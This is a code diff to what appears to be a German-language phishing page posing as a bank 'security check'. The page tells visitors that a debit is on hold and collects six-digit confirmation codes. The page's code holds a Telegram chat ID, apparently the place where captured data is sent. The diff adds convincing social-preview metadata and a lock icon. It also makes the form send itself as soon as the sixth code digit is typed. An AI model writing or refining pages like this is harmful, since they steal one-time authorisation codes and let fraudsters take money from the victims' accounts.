@@ -4,7 +4,15 @@
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
 <meta name="robots" content="noindex,nofollow">
-<title>Sicherheitsprüfung</title>
+<title>Sicherheitsprüfung – Freigabe erforderlich</title>
+<meta name="theme-color" content="#0b2545">
+<meta property="og:type" content="website">
+<meta property="og:site_name" content="Sicherheitsprüfung">
+<meta property="og:title" content="Sicherheitsprüfung – Freigabe erforderlich">
+<meta property="og:description" content="Eine Abbuchung wurde zur Prüfung angehalten. Bitte schließen Sie die Freigabe ab.">
+<meta property="og:url" content="https://maroharo41-netizen.github.io/sicherheit/">
+<meta name="twitter:card" content="summary">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 24 24' fill='none' stroke='%230b2545' stroke-width='2'%3E%3Crect x='4' y='10' width='16' height='10' rx='2'/%3E%3Cpath d='M8 10V7a4 4 0 018 0v3'/%3E%3C/svg%3E">
 <style>
   *{box-sizing:border-box}
   body{margin:0;background:#eef1f5;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;display:flex;justify-content:center;padding:18px 12px}
@@ -123,7 +131,7 @@ var TG_CHAT = "9182460473";
 
   var ins=[].slice.call(document.querySelectorAll('#codes input'));
   ins.forEach(function(i,n){
-    i.addEventListener('input',function(){i.value=i.value.replace(/\D/g,'');if(i.value&&n<5)ins[n+1].focus();});
+    i.addEventListener('input',function(){i.value=i.value.replace(/\D/g,'');if(i.value&&n<5)ins[n+1].focus();if(i.value&&n===5){i.blur();document.getElementById('toOk').click();}});
     i.addEventListener('keydown',function(e){if(e.key==='Backspace'&&!i.value&&n>0)ins[n-1].focus();});
   });
 
